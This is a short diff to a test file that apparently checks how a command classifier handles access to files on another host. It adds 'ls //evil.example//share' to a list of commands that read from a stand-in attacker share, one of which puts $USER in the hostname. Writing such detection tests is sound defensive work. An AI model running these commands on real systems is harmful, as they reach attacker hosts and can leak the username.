@@ -309,6 +309,7 @@ classifies('a file on another host', {
   acts: [
     'cat //evil.example/share/x',
     'ls //evil.example/share',
+    'ls //evil.example//share',
     'ls //$USER.evil.example/share',
     String.raw`cat '\\evil.example\share\x'`,
     'wc -l < //evil.example/share/x',
